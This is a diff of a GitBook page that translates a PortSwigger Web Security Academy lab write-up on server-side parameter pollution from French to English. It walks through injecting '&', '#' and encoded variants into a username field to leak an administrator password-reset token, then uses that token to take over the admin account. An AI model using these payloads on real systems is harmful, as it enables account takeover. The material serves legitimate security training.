@@ -1,29 +1,48 @@
 ---
+description: >-
+  Server-side Parameter Pollution in the Query String notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: plug
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Server-side Parameter Pollution in the Query String
 
-# Pollution de paramètres côté serveur dans la query string
-
-### Exploiting server-side parameter pollution in a query string
+### Exploiting Server-side Parameter Pollution in a Query String
 
 {% embed url="https://portswigger.net/web-security/api-testing/server-side-parameter-pollution/lab-exploiting-server-side-parameter-pollution-in-query-string" %}
 
-**Objectif du laboratoire**\
-Se connecter en tant qu’administrateur puis supprimer l’utilisateur **carlos**.
+**Lab objective**\
+Log in as administrator and then delete user **carlos**.
 
-#### Fonctionnalité _Forgot password_
+#### Functionality Forgot Password
 
-Une fonctionnalité de réinitialisation de mot de passe est disponible.
+A password reset feature is available.
 
 <figure><img src="../../.gitbook/assets/{9B732EA6-DD9F-4789-BCAF-FCEC70EE0235}.png" alt=""><figcaption></figcaption></figure>
 
-La requête envoyée côté serveur est la suivante :
+The request sent to the server is as follows:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator
 ```
 
-La réponse du serveur est :
+The server response is:
 
 ```json
 {
@@ -34,21 +53,21 @@ La réponse du serveur est :
 
 <figure><img src="../../.gitbook/assets/{A54A7CCD-2894-4089-AE15-958835C18396}.png" alt=""><figcaption></figcaption></figure>
 
-#### Tentatives de pollution de paramètres
+#### Attempts to Pollution Parameters
 
-On essaie d’ajouter un nouveau paramètre via `&` :
+Try to add a new parameter via `&`:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator&test=test
 ```
 
-ou encodé :
+or encoded:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator%26test=test
 ```
 
-Le serveur répond :
+The server answers:
 
 ```json
 {
@@ -56,21 +75,21 @@ Le serveur répond :
 }
 ```
 
-#### Utilisation du caractère `#`
+#### Using the `#` Character
 
-Avec `#`, le comportement change :
+With `#`, behavior changes:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator#test=test
 ```
 
-ou encodé :
+or encoded:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator%23test=test
 ```
 
-Réponse du serveur :
+Server response:
 
 ```json
 {
@@ -78,9 +97,9 @@ Réponse du serveur :
 }
 ```
 
-Cela indique l’existence d’un paramètre **field** attendu côté serveur.
+This indicates the existence of a **field** parameter expected on the server side.
 
-#### Découverte du paramètre `field`
+#### Discovery of the `field` Parameter
 
 On envoie alors :
 
@@ -88,13 +107,13 @@ On envoie alors :
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator&field=test
 ```
 
-Ensuite, on combine `field` avec `#` pour injecter des valeurs supplémentaires :
+Then we combine `field` with `#` to inject additional values:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator&field=x#
 ```
 
-ou encodé :
+or encoded:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator%26field=x%23
@@ -102,18 +121,18 @@ csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator%26field=x%23
 
 <figure><img src="../../.gitbook/assets/{AFCCC233-C3E2-4A82-AD56-82807CA60D76}.png" alt=""><figcaption></figcaption></figure>
 
-En testant différentes **server-side variable names**, on obtient une réponse valide avec le code **200**, révélant les champs **email** et **username**.
+By testing different **server-side variable names**, you get a valid answer with the code **200**, revealing the fields **email** and **username**.
 
 <figure><img src="../../.gitbook/assets/{36C55901-E1A3-4812-8033-3D1F36570C6A}.png" alt=""><figcaption></figcaption></figure>
 
-#### Analyse du fichier JavaScript _forgot-password.js_
+#### Analysis of JavaScript File forgot-password.js
 
-Un fichier JavaScript accessible révèle la logique suivante :
+An accessible JavaScript file reveals the following logic:
 
-* Les données du formulaire sont encodées manuellement.
-* La requête est envoyée via `fetch` en POST.
-* Si la réponse contient la propriété `result`, le message _Please check your email_ est affiché.
-* Un paramètre **reset-token** est récupéré depuis la query string :
+* The form data is manually encoded.
+* The query is sent via `fetch` in POST.
+* If the answer contains the `result` property, the message  Please check your email  is displayed.
+* A **reset-token** parameter is recovered from the query string:
 
 ```javascript
 let forgotPwdReady = (callback) => {
@@ -193,17 +212,17 @@ forgotPwdReady(() => {
 });
 ```
 
-Cela confirme l’existence d’un paramètre **reset\_token** exploitable.
+This confirms the existence of a usable **reset\ token** parameter.
 
-#### Exploitation du paramètre `reset_token`
+#### Operating the `reset_token` Parameter
 
-On injecte alors ce paramètre via la pollution serveur :
+This parameter is then injected via server pollution:
 
 ```bash
 csrf=MTAvOmFchCqpCjEEyY6azPU4tdsDvpQl&username=administrator%26field=reset_token%23
 ```
 
-Le serveur répond :
+The server answers:
 
 ```json
 {
@@ -213,14 +232,14 @@ Le serveur répond :
 
 <figure><img src="../../.gitbook/assets/{2143BA52-D807-4754-A6C9-5D412B0E791D}.png" alt=""><figcaption></figcaption></figure>
 
-#### Réinitialisation du mot de passe administrateur
+#### Reset Administrator Password
 
-En utilisant le token obtenu, on accède à l’URL suivante :
+Using the token obtained, you access the following URL:
 
 ```bash
 /forgot-password?reset_token=62ptz5mdgs48omh0u3uf3z7b7w9kiybt
 ```
 
-Cela permet de réinitialiser le mot de passe de l’administrateur, se connecter avec ce compte, puis supprimer l’utilisateur **carlos**, validant ainsi le laboratoire.
+This allows you to reset the administrator's password, log in with this account, and then delete the user **carlos**, thereby validating the lab.
 
 <figure><img src="../../.gitbook/assets/{A489DFA8-7409-4871-B5B3-58243240F22D}.png" alt=""><figcaption></figcaption></figure>
